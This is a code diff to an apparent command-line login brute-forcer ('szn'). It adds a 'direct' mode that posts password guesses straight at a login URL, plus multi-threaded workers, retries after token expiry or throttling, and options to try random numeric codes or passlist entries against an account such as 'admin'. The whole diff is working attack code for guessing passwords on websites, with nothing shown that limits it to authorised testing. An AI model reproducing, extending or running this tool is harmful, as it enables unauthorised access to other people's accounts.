@@ -1160,18 +1160,58 @@ class LoginPage:
         if self.user_field:
             data[self.user_field] = user
         data[self.pass_field] = password
-        body = urllib.parse.urlencode(data)
-        origin = urllib.parse.urlsplit(self.url)
-        extra = {
-            "content-type": "application/x-www-form-urlencoded",
-            "referer": self.url,
-            "origin": f"{origin.scheme}://{origin.netloc}",
-        }
-        if self.method == "post":
-            return self.browser.get(self.path, method="POST",
-                                    body=body.encode(), extra=extra)
-        sep = "&" if "?" in self.path else "?"
-        return self.browser.get(self.path + sep + body, extra=extra)
+        return _submit(self.browser, self.path, self.url, self.method, data)
+
+
+def _submit(browser, path: str, url: str, method: str, data: dict) -> dict:
+    """Form-encode and send. Shared by the parsed form and the direct route."""
+    body = urllib.parse.urlencode(data)
+    origin = urllib.parse.urlsplit(url)
+    extra = {
+        "content-type": "application/x-www-form-urlencoded",
+        "referer": url,
+        "origin": f"{origin.scheme}://{origin.netloc}",
+    }
+    if method == "post":
+        return browser.get(path, method="POST", body=body.encode(), extra=extra)
+    sep = "&" if "?" in path else "?"
+    return browser.get(path + sep + body, extra=extra)
+
+
+class DirectPage:
+    """No page parse. The value goes straight at the url as a form post.
+
+    This is the route for an endpoint with no form to read - an api login, a box
+    drawn by script, or a page whose token handling would swallow every attempt.
+    Nothing is carried: no hidden fields, no cookie from a page load, only the
+    field names the operator gave. The exactly-one-password-field rule does not
+    apply here, because nothing is read.
+    """
+
+    def __init__(self, url: str, timeout: float = 8.0,
+                 user_field: str = "", pass_field: str = "") -> None:
+        self.url = norm_url(url)
+        self.timeout = timeout
+        self.browser = Browser(self.url, timeout=timeout, insecure=True)
+        self.path = _url_path(self.url)
+        self.method = "post"
+        self.hidden: dict[str, str] = {}
+        self.user_field = user_field
+        self.pass_field = pass_field or "password"
+        self.error = ""
+        self.ready = True
+
+    def refresh(self) -> bool:
+        return True
+
+    def submit(self, user: str, password: str) -> dict:
+        data = {}
+        if self.user_field:
+            data[self.user_field] = user
+        data[self.pass_field] = password
+        # Always POST. The page's own method is never read on this route, so a
+        # form that says GET cannot turn the attempt into a query string.
+        return _submit(self.browser, self.path, self.url, "post", data)
 
 
 def _shape(r: dict) -> dict:
@@ -1220,8 +1260,11 @@ def _judge(base: dict, r: dict, success_text: str, fail_text: str) -> tuple[bool
 def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
                     fail_text: str, delay: float, values, lock, counter: list,
                     stop: threading.Event, results: list, bases: list,
-                    warnings: list, refresh_every: int = 25) -> None:
-    form = LoginPage(page, timeout)
+                    warnings: list, refresh_every: int = 25,
+                    user_field: str = "", pass_field: str = "",
+                    mode: str = "form") -> None:
+    maker = DirectPage if mode == "direct" else LoginPage
+    form = maker(page, timeout, user_field, pass_field)
     if not form.ready:
         with lock:
             results.append((0, "", 0, 0, "", "form error", form.error))
@@ -1251,8 +1294,8 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
         tries += 1
         # A token that expired or a server that throttled is not a wrong
         # password: refresh the page and resend the same value before it
-        # counts as an attempt.
-        for _retry in range(2):
+        # counts as an attempt. Nothing to refresh on the direct route.
+        for _retry in range(2 if mode != "direct" else 0):
             status = r.get("status", 0)
             if status in (419, 440):
                 form.refresh()
@@ -1295,18 +1338,24 @@ def _classes(value: str) -> str:
 
 
 def _run_attempts(page: str, a, values, label: str) -> int:
-    """Shared body of both tools: build the form, run the values, report."""
-    form = LoginPage(page, a.timeout, a.user_field, a.pass_field)
+    """Shared body of both tools: build the request, run the values, report."""
+    mode = getattr(a, "mode", "form")
+    maker = DirectPage if mode == "direct" else LoginPage
+    form = maker(page, a.timeout, a.user_field, a.pass_field)
     if not form.ready:
         log("err", form.error)
         return 1
 
+    how = "direct" if mode == "direct" else "form"
     print(style(f"  target   {page}", PURPLE))
-    print(style(f"  sends to {page}  ({form.method.upper()})", PURPLE))
+    print(style(f"  sends to {page}  ({form.method.upper()}, {how})", PURPLE))
     fields = form.pass_field if not form.user_field else \
         f"{form.user_field} + {form.pass_field}"
     carried = f"   ({len(form.hidden)} hidden field(s) carried)" if form.hidden else ""
     print(style(f"  fields   {fields}{carried}", DIM, GREY))
+    if mode == "direct" and a.user and not form.user_field:
+        print(style("  note     no user field given - sending the password only",
+                    YELLOW))
 
     workers = max(1, a.workers)
     lock = threading.Lock()
@@ -1323,7 +1372,8 @@ def _run_attempts(page: str, a, values, label: str) -> int:
         t = threading.Thread(
             target=_attempt_worker,
             args=(page, a.timeout, a.user, a.success_text, a.fail_text, a.delay,
-                  values, lock, counter, stop, results, bases, warnings),
+                  values, lock, counter, stop, results, bases, warnings,
+                  25, a.user_field, a.pass_field, mode),
             daemon=True)
         t.start()
         threads.append(t)
@@ -1390,6 +1440,7 @@ def _run_attempts(page: str, a, values, label: str) -> int:
         "pass_field": form.pass_field,
         "user": a.user,
         "mode": label,
+        "sent_as": mode,
         "started": now_stamp(),
         "seconds": round(elapsed, 2),
         "attempts": len(results),
@@ -1470,12 +1521,16 @@ def cmd_passlist(argv):
 
 @register("random", "website",
           "try random numbers, or a passlist, against one login page",
-          "szn random <url> [--source numbers|passlist] [--length 6] [--list file] "
-          "[--count 100] [--user admin] [--output file]",
+          "szn random <url> [--mode form|direct] [--source numbers|passlist] "
+          "[--length 6] [--list file] [--count 100] [--user admin] [--output file]",
           aliases=("randbf", "numbf"),
           params=(
               Param("login page", "", "text",
                     "the full address, e.g. https://site.com/login"),
+              Param("send as", "--mode", "choice",
+                    "form: read the login box and carry its hidden fields. "
+                    "direct: always POST the value straight at the url, nothing read",
+                    "form", ("form", "direct")),
               Param("values from", "--source", "choice",
                     "random numbers, or words from a passlist", "numbers",
                     ("numbers", "passlist")),
@@ -1495,11 +1550,16 @@ def cmd_passlist(argv):
           ))
 def cmd_random(argv):
     p = _parser("random",
-                "Ask which values to try - random numbers of one length, or the lines "
-                "of a passlist - then send each at one login page. The page must hold "
-                "exactly one password field.")
-    _common_args(p, "The page must have exactly one password field. A wrong attempt "
-                    "is sent first to learn what rejection looks like.")
+                "Ask how to send and which values to try, then send each at one "
+                "login page. form reads the login box and carries its hidden "
+                "fields; direct posts the value straight at the url.")
+    _common_args(p, "form needs a page with exactly one password field. direct reads "
+                    "nothing - it posts --pass-field (default: password) at the url. "
+                    "A wrong attempt is sent first to learn what rejection looks like.")
+    p.add_argument("--mode", choices=("form", "direct"), default="form",
+                   help="form: parse the login box, carry its hidden fields and "
+                        "follow its method. direct: always POST the value straight "
+                        "at the url, carrying nothing")
     p.add_argument("--source", choices=("numbers", "passlist"), default="numbers",
                    help="numbers: random digits only. passlist: the lines of a list")
     p.add_argument("--length", type=int, default=6,
